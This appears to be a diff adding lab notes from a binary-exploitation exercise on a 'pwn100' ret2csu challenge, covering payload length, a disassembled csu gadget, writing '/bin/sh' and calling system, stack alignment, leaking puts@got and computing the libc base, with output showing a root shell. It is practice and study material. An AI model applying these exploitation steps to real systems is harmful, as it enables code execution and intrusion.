@@ -1,0 +1,40 @@
+[banner string]
+0x400784:	"bye~"
+
+[why payload must be exactly 200 bytes]
+sub_40068e:  lea rax,[rbp-0x40]; mov edx,0xa; mov esi,0xc8; call read_loop
+read_loop:   for (i=0; i<count(=200); i++) read(0, buf+i, 1);
+=> the loop always performs 200 read() calls. Fewer bytes -> it blocks;
+   extra bytes stay in the pipe and shift the NEXT stage payload.
+
+[why edi is only 32-bit: mov edi,r15d]
+
+/mnt/e/projects/BinarySecurityLab/experiments/07_advanced/01_medium_ret2csu/pwn100:     file format elf64-x86-64
+
+
+Disassembly of section .text:
+
+0000000000400746 <.text+0x1f6>:
+  400746:	44 89 ff             	mov    edi,r15d
+  400749:	41 ff 14 dc          	call   QWORD PTR [r12+rbx*8]
+=> a libc address (0x7f....) cannot be passed as the first argument;
+   hence "/bin/sh" is written into 0x601060 and system is reached via
+   the 64-bit pointer stored at [r12+rbx*8].
+
+[experiment A: libc system needs 16-byte stack alignment (movaps)]
+stage4 without alignment ret -> poll = -11
+
+[experiment B: adding one ret (0x400764) fixes it]
+stage4 with alignment ret -> OUT: b'bye~\nPWNED_ALIGN\nuid=0(root) gid=0(root) groups=0(root)\n'
+
+[experiment C: leak parsing must not use recvline]
+puts(puts@got) prints 6 bytes (x86-64 addresses have 6 significant bytes;
+the 7th is 0x00). If a leaked byte is 0x0a, recvline() truncates AND leaves
+the rest to be eaten by the next stage read_loop -> payload shifted.
+Deterministic fix used in exp7.py: recv(6) + recv(1).
+
+[experiment D: leaked puts vs /proc/<pid>/maps]
+leaked puts   = 0x785d72087cc0
+computed base = 0x785d72000000
+maps base     = 0x785d72000000
+match         = True
